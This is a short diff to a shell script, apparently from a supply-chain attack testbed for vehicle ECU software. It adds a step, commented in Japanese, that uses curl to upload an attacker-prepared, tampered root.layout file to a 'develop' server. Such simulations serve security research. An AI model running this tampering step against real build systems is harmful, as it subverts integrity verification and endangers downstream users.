@@ -30,3 +30,8 @@ else
     echo ">>    存在しない引数です：$1"
     exit 1
 fi
+
+# develop VMに改ざん済みroot.layoutを格納
+echo ">>    developに改ざんしたroot.layoutを格納"
+curl -F "file=@${ATTACKER_LAYOUT}/ecu01/root.layout" \
+     -F "path=suppliers_repo/layout_file/"  http://develop:8000/upload
